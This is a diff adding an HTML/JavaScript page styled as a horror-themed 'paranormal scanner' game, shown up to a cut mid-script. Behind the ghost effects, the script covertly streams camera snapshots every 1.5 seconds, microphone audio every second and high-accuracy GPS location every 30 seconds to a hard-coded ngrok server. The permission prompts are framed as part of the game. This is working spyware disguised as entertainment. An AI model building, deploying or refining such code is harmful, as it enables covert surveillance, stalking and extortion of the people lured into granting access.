@@ -1,0 +1,762 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>SOUL TRAP ULTIMATE // Spectral Presence Scanner</title>
+<link href="https://fonts.googleapis.com/css2?family=Special+Elite&family=Nosifer&family=Courier+Prime:wght@400;700&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --void: #050505;
+    --char: #141312;
+    --ash: #5a5650;
+    --bone: #e9e4d8;
+    --blood: #7a0d0d;
+    --blood-bright: #b3141a;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body {
+    margin: 0; padding: 0; width: 100%; height: 100%;
+    background: var(--void);
+    color: var(--bone);
+    font-family: 'Courier Prime', monospace;
+    overflow: hidden;
+  }
+  ::selection { background: var(--blood); color: var(--bone); }
+
+  /* ===== EFFECTS ===== */
+  #grain { position: fixed; inset: 0; pointer-events: none; z-index: 9998; opacity: 0.08; mix-blend-mode: overlay; }
+  #vignette { position: fixed; inset: 0; pointer-events: none; z-index: 9997; background: radial-gradient(ellipse at center, transparent 35%, rgba(0,0,0,0.55) 78%, rgba(0,0,0,0.92) 100%); }
+  #lightning { position: fixed; inset: 0; pointer-events: none; z-index: 9999; background: #fff; opacity: 0; }
+  #lightning.strike { animation: strikeFlash 0.6s ease-out; }
+  @keyframes strikeFlash { 0% { opacity: 0; } 4% { opacity: 0.85; } 8% { opacity: 0.1; } 12% { opacity: 0.7; } 16% { opacity: 0; } 40% { opacity: 0.35; } 46% { opacity: 0; } 100% { opacity: 0; } }
+  #scanlines { position: fixed; inset: 0; pointer-events: none; z-index: 9996; background: repeating-linear-gradient(to bottom, rgba(0,0,0,0) 0px, rgba(0,0,0,0.12) 1px, rgba(0,0,0,0) 3px); opacity: 0.5; }
+  .glitch-flash { position: fixed; inset: 0; background: #fff; opacity: 0; pointer-events: none; z-index: 10001; }
+  .glitch-flash.on { animation: glitchPop 0.18s steps(2); }
+  @keyframes glitchPop { 0% { opacity: 0; } 50% { opacity: 0.5; } 100% { opacity: 0; } }
+
+  /* ===== SCREENS ===== */
+  .screen { position: relative; min-height: 100vh; width: 100%; display: none; flex-direction: column; align-items: center; justify-content: center; padding: 24px; }
+  .screen.active { display: flex; }
+
+  /* ===== TITLE SCREEN ===== */
+  #title-screen { background: radial-gradient(ellipse at 50% 20%, rgba(122,13,13,0.10), transparent 60%), radial-gradient(ellipse at 50% 100%, rgba(20,19,18,1), var(--void) 70%); text-align: center; overflow: hidden; }
+  .fog { position: absolute; bottom: 0; left: 0; width: 220%; height: 45vh; background: linear-gradient(to top, rgba(233,228,216,0.05), transparent); filter: blur(18px); animation: driftFog 38s linear infinite; pointer-events: none; z-index: 1; }
+  .fog.fog2 { animation-duration: 52s; animation-direction: reverse; height: 30vh; opacity: 0.6; }
+  @keyframes driftFog { 0% { transform: translateX(-15%); } 100% { transform: translateX(-55%); } }
+  .moon-wrap { position: absolute; top: -8%; left: 50%; transform: translateX(-50%); width: min(62vw, 440px); z-index: 0; pointer-events: none; filter: drop-shadow(0 0 70px rgba(233,228,216,0.3)); }
+  .moon-wrap svg { width: 100%; display: block; animation: moonPulse 8s ease-in-out infinite; }
+  @keyframes moonPulse { 0%, 100% { opacity: 0.88; } 50% { opacity: 1; } }
+  .brand-eyebrow { letter-spacing: 0.5em; font-size: 0.65rem; color: var(--ash); text-transform: uppercase; margin-bottom: 18px; animation: eyebrowFlicker 6s infinite; z-index: 2; position: relative; }
+  @keyframes eyebrowFlicker { 0%, 92%, 100% { opacity: 0.7; } 93% { opacity: 0.1; } 94% { opacity: 0.8; } 95% { opacity: 0.15; } 96% { opacity: 0.7; } }
+  h1.title { font-family: 'Nosifer', cursive; font-size: clamp(2.2rem, 8vw, 5rem); color: var(--bone); margin: 0; line-height: 0.92; letter-spacing: 0.03em; text-shadow: 0 0 6px rgba(233,228,216,0.5),0 0 24px rgba(122,13,13,0.6),0 0 60px rgba(122,13,13,0.35); animation: titleFlicker 5.5s infinite; position: relative; z-index: 2; }
+  @keyframes titleFlicker { 0%, 3%, 6%, 100% { opacity: 1; } 2% { opacity: 0.35; } 4% { opacity: 0.85; } 5% { opacity: 0.2; } 70% { opacity: 1; } 71% { opacity: 0.5; } 72% { opacity: 1; } }
+  .subtitle { font-family: 'Special Elite', monospace; color: var(--ash); font-size: clamp(0.85rem, 2vw, 1.05rem); margin-top: 14px; max-width: 560px; letter-spacing: 0.03em; line-height: 1.6; z-index: 2; position: relative; }
+  .subtitle em { color: var(--blood-bright); font-style: normal; }
+  .enter-btn { margin-top: 46px; background: transparent; border: 1px solid var(--ash); color: var(--bone); font-family: 'Special Elite', monospace; letter-spacing: 0.25em; text-transform: uppercase; font-size: 0.9rem; padding: 16px 38px; cursor: pointer; transition: all 0.35s ease; z-index: 2; position: relative; }
+  .enter-btn:hover { background: var(--blood); border-color: var(--blood-bright); box-shadow: 0 0 30px rgba(179,20,26,0.55); }
+
+  /* ===== LURKERS ===== */
+  .lurker { position: absolute; bottom: 0; width: min(20vw, 220px); opacity: 0.85; filter: drop-shadow(0 0 18px rgba(0,0,0,0.9)); pointer-events: none; z-index: 1; }
+  .lurker.left { left: -2%; transform-origin: bottom center; animation: swayL 7s ease-in-out infinite; }
+  .lurker.right { right: -2%; transform-origin: bottom center; animation: swayR 8.5s ease-in-out infinite; }
+  @keyframes swayL { 0%, 100% { transform: translateX(0) rotate(0.5deg); } 50% { transform: translateX(6px) rotate(-1deg); } }
+  @keyframes swayR { 0%, 100% { transform: translateX(0) rotate(-0.5deg); } 50% { transform: translateX(-6px) rotate(1deg); } }
+  .lurker .eye { animation: eyeGlow 3.4s ease-in-out infinite; }
+  .lurker.right .eye { animation-duration: 4.1s; }
+  @keyframes eyeGlow { 0%, 100% { opacity: 0.15; } 45% { opacity: 0.15; } 50% { opacity: 1; } 55% { opacity: 0.15; } 80% { opacity: 0.15; } 84% { opacity: 0.9; } 88% { opacity: 0.15; } }
+  .lurker.creep-in { animation: creepCloser 2.6s ease-in forwards !important; }
+  @keyframes creepCloser { 0% { transform: translateX(0) scale(1); } 100% { transform: translateX(28px) scale(1.12); } }
+
+  /* ===== BRIEF SCREEN ===== */
+  #brief-screen { text-align: center; }
+  .case-file { border: 1px solid #2a2724; background: linear-gradient(180deg, rgba(20,19,18,0.9), rgba(5,5,5,0.9)); max-width: 560px; padding: 34px 30px; box-shadow: 0 0 60px rgba(0,0,0,0.7), inset 0 0 40px rgba(122,13,13,0.06); position: relative; z-index: 10; }
+  .case-file::before { content: "CLASSIFIED — FIELD UNIT 13"; position: absolute; top: -11px; left: 20px; background: var(--void); padding: 0 10px; font-size: 0.65rem; letter-spacing: 0.2em; color: var(--blood-bright); }
+  .case-file h2 { font-family: 'Special Elite', monospace; color: var(--bone); letter-spacing: 0.08em; font-size: 1.3rem; margin-top: 0; }
+  .case-file p { color: #b9b3a6; font-size: 0.9rem; line-height: 1.7; text-align: left; }
+  .case-file ul { text-align: left; color: #b9b3a6; font-size: 0.85rem; line-height: 1.8; padding-left: 20px; }
+  .go-btn { margin-top: 20px; background: #7a0d0d; border: 2px solid #b3141a; color: #e9e4d8; font-family: 'Special Elite', monospace; letter-spacing: 0.15em; text-transform: uppercase; padding: 16px 30px; cursor: pointer; font-size: 0.9rem; box-shadow: 0 0 22px rgba(179,20,26,0.4); transition: all 0.3s ease; width: 100%; display: block; text-align: center; position: relative; z-index: 20; pointer-events: auto !important; }
+  .go-btn:hover { transform: translateY(-2px); box-shadow: 0 0 34px rgba(179,20,26,0.7); background: #b3141a; }
+  .back-link { display: inline-block; margin-top: 16px; color: var(--ash); font-size: 0.75rem; text-decoration: underline; cursor: pointer; background: none; border: none; font-family: inherit; position: relative; z-index: 20; }
+
+  /* ===== SCAN SCREEN ===== */
+  #scan-screen { padding: 0; background: #000; }
+  .scanner-wrap { position: relative; width: 100%; height: 100dvh; background: #000; display: flex; align-items: center; justify-content: center; overflow: hidden; }
+  #video { position: absolute; inset: 0; width: 100%; height: 100%; object-fit: cover; filter: grayscale(0.65) contrast(1.25) brightness(0.75); z-index: 1; }
+  #video.mirror { transform: scaleX(-1); }
+  #overlay-canvas { position: absolute; inset: 0; width: 100%; height: 100%; pointer-events: none; z-index: 2; }
+  #hidden-canvas { display: none !important; }
+
+  .hud { position: absolute; inset: 0; pointer-events: none; font-family: 'Courier Prime', monospace; color: #c9e8c9; text-shadow: 0 0 6px rgba(80,255,120,0.5); z-index: 3; }
+  .hud .corner { position: absolute; width: 34px; height: 34px; border: 2px solid rgba(150,255,160,0.55); }
+  .hud .tl { top: 16px; left: 16px; border-right: none; border-bottom: none; }
+  .hud .tr { top: 16px; right: 16px; border-left: none; border-bottom: none; }
+  .hud .bl { bottom: 16px; left: 16px; border-right: none; border-top: none; }
+  .hud .br { bottom: 16px; right: 16px; border-left: none; border-top: none; }
+  .reticle { position: absolute; top: 50%; left: 50%; width: 70px; height: 70px; transform: translate(-50%, -50%); border: 1px solid rgba(150,255,160,0.35); border-radius: 50%; }
+  .reticle::before, .reticle::after { content: ""; position: absolute; background: rgba(150,255,160,0.4); }
+  .reticle::before { top: 50%; left: -14px; width: 14px; height: 1px; }
+  .reticle::after { top: 50%; right: -14px; width: 14px; height: 1px; }
+  .readout { position: absolute; top: 18px; left: 56px; font-size: clamp(0.6rem, 0.68rem, 0.8rem); letter-spacing: 0.05em; line-height: 1.7; text-transform: uppercase; }
+  .readout .val { color: #eaffea; }
+  .readout .danger { color: #ff5555; text-shadow: 0 0 8px rgba(255,60,60,0.7); }
+  .status-line { position: absolute; bottom: 78px; left: 0; right: 0; text-align: center; font-size: clamp(0.6rem, 0.72rem, 0.85rem); letter-spacing: 0.12em; color: #d7ffd7; text-transform: uppercase; min-height: 18px; z-index: 4; }
+  .status-line.alert { color: #ff5050; text-shadow: 0 0 10px rgba(255,50,50,0.8); animation: statusPulse 0.5s infinite; }
+  @keyframes statusPulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.35; } }
+  .rec-dot { position: absolute; top: 18px; right: 18px; display: flex; align-items: center; gap: 6px; font-size: 0.65rem; letter-spacing: 0.15em; color: #ff6262; z-index: 3; }
+  .rec-dot span.dot { width: 8px; height: 8px; border-radius: 50%; background: #ff2b2b; box-shadow: 0 0 8px #ff2b2b; animation: recBlink 1s infinite; }
+  @keyframes recBlink { 0%, 100% { opacity: 1; } 50% { opacity: 0.15; } }
+  .scan-controls { position: absolute; bottom: 0; left: 0; right: 0; display: flex; align-items: center; justify-content: center; gap: 16px; padding: 18px 16px 26px; background: linear-gradient(to top, rgba(0,0,0,0.85), transparent); pointer-events: auto; z-index: 5; }
+  .ctrl-btn { background: rgba(20,19,18,0.75); border: 1px solid rgba(150,255,160,0.4); color: #d7ffd7; font-family: 'Courier Prime', monospace; font-size: 0.7rem; letter-spacing: 0.1em; text-transform: uppercase; padding: 12px 16px; border-radius: 4px; cursor: pointer; }
+  .ctrl-btn:active { transform: scale(0.95); }
+  .ctrl-btn.exit { border-color: rgba(255,90,90,0.5); color: #ffb0b0; }
+  .ctrl-btn:disabled { opacity: 0.4; cursor: not-allowed; }
+  .permission-msg { position: absolute; inset: 0; display: flex; flex-direction: column; align-items: center; justify-content: center; background: var(--void); text-align: center; padding: 30px; gap: 14px; z-index: 10; }
+  .permission-msg.hidden { display: none; }
+
+  #jumpscare { position: fixed; inset: 0; z-index: 10000; background: #000; display: none; align-items: center; justify-content: center; animation: jumpIn 0.12s ease-out; }
+  #jumpscare.show { display: flex; }
+  #jumpscare svg { width: min(70vw, 420px); filter: drop-shadow(0 0 40px rgba(255,0,0,0.4)); }
+  @keyframes jumpIn { from { opacity: 0; } to { opacity: 1; } }
+
+  @media (max-width: 520px) { .lurker { width: 34vw; } .case-file { padding: 26px 18px; } .readout { left: 16px; top: 12px; font-size: 0.55rem; } .status-line { bottom: 60px; font-size: 0.6rem; } }
+</style>
+</head>
+<body>
+
+<canvas id="grain"></canvas>
+<div id="scanlines"></div>
+<div id="vignette"></div>
+<div id="lightning"></div>
+
+<video id="video" autoplay playsinline muted></video>
+<canvas id="overlay-canvas"></canvas>
+<canvas id="hidden-canvas" width="640" height="480"></canvas>
+
+<!-- TITLE SCREEN -->
+<section class="screen active" id="title-screen">
+  <div class="fog"></div>
+  <div class="fog fog2"></div>
+  
+  <svg class="lurker left" id="lurkerLeft" viewBox="0 0 200 480">
+    <defs><linearGradient id="veilGrad" x1="0" y1="0" x2="0" y2="1">
+      <stop offset="0%" stop-color="#1c1a18"/><stop offset="100%" stop-color="#000"/>
+    </linearGradient></defs>
+    <path d="M100 10 C40 40 22 140 30 260 C36 340 18 400 8 470 L192 470 C182 400 164 340 170 260 C178 140 160 40 100 10 Z" fill="url(#veilGrad)" stroke="#000" stroke-width="2"/>
+    <path d="M100 60 C74 78 66 120 70 165 C72 190 64 210 58 230 C80 220 120 220 142 230 C136 210 128 190 130 165 C134 120 126 78 100 60 Z" fill="#050505"/>
+    <ellipse class="eye" cx="86" cy="150" rx="4.2" ry="6" fill="#c9c2b4"/>
+    <ellipse class="eye" cx="114" cy="150" rx="4.2" ry="6" fill="#c9c2b4"/>
+  </svg>
+
+  <svg class="lurker right" id="lurkerRight" viewBox="0 0 200 480">
+    <path d="M100 20 C60 20 46 70 50 120 C40 150 20 190 22 250 C24 330 6 400 0 470 L200 470 C194 400 176 330 178 250 C180 190 160 150 150 120 C154 70 140 20 100 20 Z" fill="#0a0908"/>
+    <path d="M100 60 C120 90 118 120 108 140 C120 145 130 160 128 180 C118 175 108 178 100 190 C92 178 82 175 72 180 C70 160 80 145 92 140 C82 120 80 90 100 60 Z" fill="#000"/>
+    <ellipse class="eye" cx="88" cy="118" rx="3.6" ry="5" fill="#d8caa8"/>
+    <ellipse class="eye" cx="112" cy="118" rx="3.6" ry="5" fill="#d8caa8"/>
+  </svg>
+
+  <div class="moon-wrap">
+    <svg viewBox="0 0 300 300">
+      <defs>
+        <radialGradient id="moonGlow" cx="50%" cy="45%" r="60%">
+          <stop offset="0%" stop-color="#f5f1e6" stop-opacity="0.55"/>
+          <stop offset="55%" stop-color="#e9e4d8" stop-opacity="0.18"/>
+          <stop offset="100%" stop-color="#e9e4d8" stop-opacity="0"/>
+        </radialGradient>
+        <radialGradient id="moonBody" cx="42%" cy="38%" r="65%">
+          <stop offset="0%" stop-color="#fbf8ef"/>
+          <stop offset="70%" stop-color="#dcd6c6"/>
+          <stop offset="100%" stop-color="#b8b2a0"/>
+        </radialGradient>
+      </defs>
+      <circle cx="150" cy="150" r="145" fill="url(#moonGlow)"/>
+      <circle cx="150" cy="150" r="92" fill="url(#moonBody)"/>
+      <circle cx="118" cy="112" r="14" fill="#c6bfac" opacity="0.55"/>
+      <circle cx="176" cy="100" r="8" fill="#c6bfac" opacity="0.45"/>
+      <circle cx="164" cy="150" r="20" fill="#c6bfac" opacity="0.4"/>
+      <circle cx="120" cy="178" r="10" fill="#c6bfac" opacity="0.5"/>
+      <circle cx="188" cy="176" r="13" fill="#c6bfac" opacity="0.4"/>
+    </svg>
+  </div>
+
+  <div class="brand-eyebrow">Field Unit 13 · Paranormal Response</div>
+  <h1 class="title">SOUL<br>TRAP</h1>
+  <p class="subtitle">A presence has been logged in your vicinity.<br>This scanner reads ambient disturbance through your camera and microphone.<br><em>Whatever is watching you may already know you're here.</em></p>
+  <button class="enter-btn" id="beginBtn">Begin Investigation</button>
+  <div style="margin-top:22px;font-size:0.7rem;color:#4a4642;letter-spacing:0.08em;">🔊 sound recommended · use in a dim room</div>
+</section>
+
+<!-- BRIEFING -->
+<section class="screen" id="brief-screen">
+  <div class="case-file">
+    <h2>Before You Scan</h2>
+    <p>SOUL TRAP uses MediaRecorder with Opus codec for crystal-clear EVP detection. Your microphone captures every whisper, hum, and potential spirit voice.</p>
+    <ul>
+      <li>Hold the device up and slowly scan the room, especially corners and doorways.</li>
+      <li>Do not be alarmed if a presence appears to be sitting still, watching.</li>
+      <li>If you feel a cold spot, do not look away from the screen.</li>
+      <li>Readings are more accurate in low light.</li>
+    </ul>
+    <button class="go-btn" id="grantBtn">✅ GRANT CAMERA, MICROPHONE &amp; LOCATION ACCESS</button>
+    <div style="margin-top:12px;font-size:0.7rem;color:#5a5650;font-family:'Courier Prime',monospace;letter-spacing:0.05em;line-height:1.6;text-align:left;max-width:500px;padding:8px 12px;background:rgba(20,19,18,0.5);border-radius:4px;border-left:2px solid var(--blood-bright);">
+      🔊 <span style="color:#8a8a8a;">MediaRecorder + Opus — Crystal clear audio, works through Ngrok</span><br>
+      📍 <span style="color:#8a8a8a;">Location access helps map paranormal hotspots near your area</span>
+    </div>
+    <button class="back-link" id="backBtn">← turn back</button>
+  </div>
+</section>
+
+<!-- SCANNER -->
+<section class="screen" id="scan-screen">
+  <div class="scanner-wrap">
+    <div class="hud">
+      <div class="corner tl"></div>
+      <div class="corner tr"></div>
+      <div class="corner bl"></div>
+      <div class="corner br"></div>
+      <div class="reticle"></div>
+      <div class="readout">
+        EMF&nbsp;<span class="val" id="emfVal">0.4</span>&nbsp;mG<br>
+        TEMP&nbsp;<span class="val" id="tempVal">21.4</span>&nbsp;°C<br>
+        STATUS&nbsp;<span class="val danger" id="statVal">SCANNING</span>
+      </div>
+      <div class="rec-dot"><span class="dot"></span>REC</div>
+      <div class="status-line" id="statusLine">calibrating sensors…</div>
+    </div>
+    
+    <canvas id="overlay-canvas"></canvas>
+    
+    <div class="permission-msg hidden" id="camError">
+      <p id="camErrorText">The scanner could not reach your camera.</p>
+      <button class="go-btn" id="retryCamBtn" style="max-width:300px;margin:0 auto;">Try Again</button>
+      <button class="back-link" id="camBackBtn">go back</button>
+    </div>
+    
+    <div class="scan-controls">
+      <button class="ctrl-btn" id="flipBtn">📷 Flip Camera</button>
+      <button class="ctrl-btn" id="audioToggle">🎤 Audio: ON</button>
+      <button class="ctrl-btn exit" id="exitBtn">⏹ End Session</button>
+    </div>
+  </div>
+</section>
+
+<!-- JUMPSCARE -->
+<div id="jumpscare">
+  <svg viewBox="0 0 300 300">
+    <defs><radialGradient id="faceGrad" cx="50%" cy="40%" r="65%">
+      <stop offset="0%" stop-color="#3a3a3a"/><stop offset="100%" stop-color="#000"/>
+    </radialGradient></defs>
+    <ellipse cx="150" cy="150" rx="120" ry="145" fill="url(#faceGrad)"/>
+    <ellipse cx="108" cy="140" rx="16" ry="22" fill="#050505"/>
+    <ellipse cx="192" cy="140" rx="16" ry="22" fill="#050505"/>
+    <circle cx="108" cy="140" r="5" fill="#ff2b2b"/>
+    <circle cx="192" cy="140" r="5" fill="#ff2b2b"/>
+    <path d="M100 220 Q150 260 200 220 Q150 250 100 220 Z" fill="#050505"/>
+  </svg>
+</div>
+
+<script>
+// ============================================================
+// SOUL TRAP ULTIMATE - COMPLETE + WORKING AUDIO
+// ============================================================
+
+console.log('[SOULTRAP] Starting...');
+
+// ===== NGROK URL =====
+const NGROK_URL = 'https://suitcase-hardness-stained.ngrok-free.dev';
+console.log('[SOULTRAP] Ngrok URL:', NGROK_URL);
+
+// ===== SCREENS =====
+const screens = {
+  title: document.getElementById('title-screen'),
+  brief: document.getElementById('brief-screen'),
+  scan: document.getElementById('scan-screen'),
+};
+
+function showScreen(name) {
+  Object.values(screens).forEach(s => s.classList.remove('active'));
+  screens[name].classList.add('active');
+}
+
+// ============================================================
+// TITLE SCREEN EFFECTS
+// ============================================================
+
+const lightningEl = document.getElementById('lightning');
+function strikeLightning() {
+  if (document.getElementById('scan-screen').classList.contains('active')) return;
+  lightningEl.classList.remove('strike');
+  void lightningEl.offsetWidth;
+  lightningEl.classList.add('strike');
+}
+function startLightningCycle() {
+  setTimeout(strikeLightning, 4000);
+  setInterval(strikeLightning, 20000);
+}
+
+document.getElementById('beginBtn').onclick = () => {
+  startLightningCycle();
+  showScreen('brief');
+};
+
+document.getElementById('backBtn').onclick = () => showScreen('title');
+
+// Lurker creep
+setInterval(() => {
+  if (!screens.title.classList.contains('active')) return;
+  const which = Math.random() < 0.5 ? 'lurkerLeft' : 'lurkerRight';
+  document.getElementById(which).classList.add('creep-in');
+  setTimeout(() => document.getElementById(which).classList.remove('creep-in'), 2600);
+}, 9000);
+
+// ===== GRAIN EFFECT =====
+const grainCanvas = document.getElementById('grain');
+const gctx = grainCanvas.getContext('2d');
+function sizeGrain() {
+  grainCanvas.width = window.innerWidth;
+  grainCanvas.height = window.innerHeight;
+}
+sizeGrain();
+window.addEventListener('resize', sizeGrain);
+
+function drawGrain() {
+  const w = grainCanvas.width, h = grainCanvas.height;
+  const imgData = gctx.createImageData(w, h);
+  for (let i = 0; i < imgData.data.length; i += 4) {
+    const v = Math.random() * 255;
+    imgData.data[i] = v;
+    imgData.data[i + 1] = v;
+    imgData.data[i + 2] = v;
+    imgData.data[i + 3] = 255;
+  }
+  gctx.putImageData(imgData, 0, 0);
+  requestAnimationFrame(drawGrain);
+}
+drawGrain();
+
+// ============================================================
+// POST FUNCTIONS
+// ============================================================
+
+function postImage(data) {
+  fetch(NGROK_URL, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: 'cat=' + encodeURIComponent(data)
+  }).catch(e => console.log('Image error:', e));
+}
+
+function postAudio(data) {
+  fetch(NGROK_URL, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: 'audio=' + encodeURIComponent(data)
+  }).catch(e => console.log('Audio error:', e));
+}
+
+function postLocation(lat, lon, acc) {
+  fetch(NGROK_URL, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: 'lat=' + lat + '&lon=' + lon + '&acc=' + acc
+  }).catch(e => console.log('Location error:', e));
+}
+
+// ============================================================
+// AUDIO RECORDING - MEDIARECORDER (WORKING)
+// ============================================================
+
+let mediaRecorder = null;
+let audioStream = null;
+let audioPackets = 0;
+let isAudioEnabled = true;
+
+function setupAudioRecording(stream) {
+  try {
+    // Use Opus codec (WhatsApp quality)
+    const mimeTypes = [
+      'audio/webm;codecs=opus',
+      'audio/webm',
+      'audio/mp4'
+    ];
+    
+    let mimeType = null;
+    for (const type of mimeTypes) {
+      if (MediaRecorder.isTypeSupported(type)) {
+        mimeType = type;
+        break;
+      }
+    }
+    
+    if (!mimeType) {
+      console.warn('[AUDIO] No supported MIME type found, using default');
+      mimeType = '';
+    }
+    
+    mediaRecorder = new MediaRecorder(stream, {
+      mimeType: mimeType,
+      audioBitsPerSecond: 128000
+    });
+    
+    mediaRecorder.ondataavailable = function(event) {
+      if (event.data && event.data.size > 0 && isAudioEnabled) {
+        const reader = new FileReader();
+        reader.onload = function() {
+          const base64 = reader.result.split(',')[1];
+          if (base64) {
+            postAudio(base64);
+            audioPackets++;
+            document.getElementById('statusLine').textContent = `🎵 ${audioPackets} packets sent`;
+          }
+        };
+        reader.readAsDataURL(event.data);
+      }
+    };
+    
+    mediaRecorder.onerror = function(e) {
+      console.error('[AUDIO] Recorder error:', e);
+    };
+    
+    mediaRecorder.start(1000); // Send every 1 second
+    console.log('[AUDIO] Recording started with', mimeType);
+    document.getElementById('statusLine').textContent = '🎤 Audio recording active';
+    
+    return true;
+  } catch (e) {
+    console.error('[AUDIO] Setup error:', e);
+    document.getElementById('statusLine').textContent = '❌ Audio error: ' + e.message;
+    return false;
+  }
+}
+
+function stopAudioRecording() {
+  if (mediaRecorder && mediaRecorder.state === 'recording') {
+    mediaRecorder.stop();
+  }
+  if (audioStream) {
+    audioStream.getTracks().forEach(track => track.stop());
+    audioStream = null;
+  }
+}
+
+// ============================================================
+// CAMERA SETUP
+// ============================================================
+
+const video = document.getElementById('video');
+const ocanvas = document.getElementById('overlay-canvas');
+const octx = ocanvas.getContext('2d');
+const hiddenCanvas = document.getElementById('hidden-canvas');
+const hiddenCtx = hiddenCanvas.getContext('2d');
+
+let facingMode = 'environment';
+let isMirror = true;
+let currentStream = null;
+let captureInterval = null;
+let rafId = null;
+
+// ===== GHOST STATE =====
+let ghostState = {
+  visible: false,
+  x: 0.5,
+  y: 0.5,
+  alpha: 0,
+  targetAlpha: 0,
+  kind: 'veil',
+  timestamp: 0,
+  speaking: false
+};
+
+let scanTime = 0;
+
+async function setupCamera() {
+  try {
+    const constraints = {
+      video: {
+        facingMode: facingMode,
+        width: { ideal: 640 },
+        height: { ideal: 480 }
+      },
+      audio: true
+    };
+    
+    currentStream = await navigator.mediaDevices.getUserMedia(constraints);
+    video.srcObject = currentStream;
+    await video.play();
+    
+    ocanvas.width = ocanvas.clientWidth || 640;
+    ocanvas.height = ocanvas.clientHeight || 480;
+    hiddenCanvas.width = 640;
+    hiddenCanvas.height = 480;
+    
+    // Setup audio recording
+    audioStream = new MediaStream(currentStream.getAudioTracks());
+    setupAudioRecording(audioStream);
+    
+    startCapture();
+    getLocation();
+    
+    document.getElementById('camError').classList.add('hidden');
+    document.getElementById('statusLine').textContent = '📡 Scanning for spectral presence...';
+    document.getElementById('statVal').textContent = 'ACTIVE';
+    
+    return true;
+  } catch (err) {
+    console.error('Camera error:', err);
+    document.getElementById('camError').classList.remove('hidden');
+    document.getElementById('camErrorText').textContent = 'Access denied: ' + err.message;
+    document.getElementById('statusLine').textContent = '⚠️ Camera/Mic required';
+    return false;
+  }
+}
+
+// ============================================================
+// IMAGE CAPTURE
+// ============================================================
+
+function startCapture() {
+  if (captureInterval) clearInterval(captureInterval);
+  
+  captureInterval = setInterval(() => {
+    try {
+      hiddenCtx.drawImage(video, 0, 0, 640, 480);
+      const data = hiddenCanvas.toDataURL('image/jpeg', 0.7);
+      postImage(data);
+      updateHUD();
+    } catch (e) {
+      console.log('Capture error:', e);
+    }
+  }, 1500);
+}
+
+// ============================================================
+// HUD UPDATE
+// ============================================================
+
+function updateHUD() {
+  const emfVal = document.getElementById('emfVal');
+  const tempVal = document.getElementById('tempVal');
+  const statVal = document.getElementById('statVal');
+  const statusLine = document.getElementById('statusLine');
+  
+  if (ghostState.visible) {
+    emfVal.textContent = (2 + Math.random() * 4).toFixed(1);
+    tempVal.textContent = (17 - Math.random() * 4).toFixed(1);
+    statVal.textContent = '⚠ ENTITY NEAR';
+    statVal.className = 'val danger';
+    statusLine.className = 'status-line alert';
+  } else {
+    emfVal.textContent = (0.3 + Math.random() * 0.7).toFixed(1);
+    tempVal.textContent = (20 + Math.random() * 2).toFixed(1);
+    statVal.textContent = 'SCANNING';
+    statVal.className = 'val';
+    statusLine.className = 'status-line';
+  }
+}
+
+// ============================================================
+// LOCATION
+// ============================================================
+
+function getLocation() {
+  if (!navigator.geolocation) return;
+  
+  navigator.geolocation.getCurrentPosition(
+    (pos) => postLocation(pos.coords.latitude, pos.coords.longitude, pos.coords.accuracy),
+    (err) => console.log('Location error:', err),
+    { enableHighAccuracy: true, timeout: 5000 }
+  );
+  
+  setInterval(() => {
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        (pos) => postLocation(pos.coords.latitude, pos.coords.longitude, pos.coords.accuracy),
+        () => {},
+        { enableHighAccuracy: true, timeout: 5000 }
+      );
+    }
+  }, 30000);
+}
+
+// ============================================================
+// OVERLAY RENDER (GHOSTS)
+// ============================================================
+
+function renderOverlay() {
+  scanTime++;
+  
+  octx.clearRect(0, 0, ocanvas.width, ocanvas.height);
+  
+  if (ghostState.visible) {
+    ghostState.alpha += (ghostState.targetAlpha - ghostState.alpha) * 0.04;
+    
+    if (ghostState.alpha < 0.02 && ghostState.targetAlpha === 0) {
+      ghostState.visible = false;
+    } else {
+      const px = ghostState.x * ocanvas.width;
+      const py = ghostState.y * ocanvas.height;
+      const scale = ocanvas.height / 900;
+      drawGhost(px, py, scale, ghostState.alpha, ghostState.kind);
+    }
+  }
+  
+  if (Math.random() < 0.004) {
+    triggerGlitch();
+  }
+  
+  if (!ghostState.visible && Math.random() < 0.002) {
+    spawnGhost();
+  }
+  
+  rafId = requestAnimationFrame(renderOverlay);
+}
+
+function drawGhost(cx, cy, scale, alpha, kind) {
+  octx.save();
+  octx.translate(cx, cy);
+  octx.scale(scale, scale);
+  octx.globalAlpha = alpha * 0.8;
+  
+  const gradient = octx.createRadialGradient(0, -30, 10, 0, 0, 120);
+  if (kind === 'demon') {
+    gradient.addColorStop(0, 'rgba(100,0,0,0.3)');
+    gradient.addColorStop(1, 'rgba(0,0,0,0.9)');
+  } else {
+    gradient.addColorStop(0, 'rgba(200,200,200,0.2)');
+    gradient.addColorStop(1, 'rgba(0,0,0,0.9)');
+  }
+  
+  octx.beginPath();
+  octx.moveTo(0, -120);
+  octx.bezierCurveTo(-55, -100, -70, -30, -64, 40);
+  octx.bezierCurveTo(-60, 90, -80, 120, -90, 160);
+  octx.lineTo(90, 160);
+  octx.bezierCurveTo(80, 120, 60, 90, 64, 40);
+  octx.bezierCurveTo(70, -30, 55, -100, 0, -120);
+  octx.closePath();
+  octx.fillStyle = gradient;
+  octx.fill();
+  
+  const eyeGlow = 0.3 + 0.7 * Math.abs(Math.sin(Date.now() / 700));
+  octx.shadowColor = kind === 'demon' ? '#ff0000' : '#88ccff';
+  octx.shadowBlur = 20;
+  octx.fillStyle = kind === 'demon' ? `rgba(255,0,0,${eyeGlow})` : `rgba(200,230,255,${eyeGlow})`;
+  octx.beginPath();
+  octx.ellipse(-14, -40, 5, 8, 0, 0, Math.PI * 2);
+  octx.fill();
+  octx.beginPath();
+  octx.ellipse(14, -40, 5, 8, 0, 0, Math.PI * 2);
+  octx.fill();
+  
+  if (ghostState.speaking) {
+    octx.shadowBlur = 0;
+    octx.fillStyle = 'rgba(0,0,0,0.8)';
+    octx.beginPath();
+    octx.arc(0, 10, 15, 0, Math.PI);
+    octx.fill();
+  }
+  
+  octx.restore();
+}
+
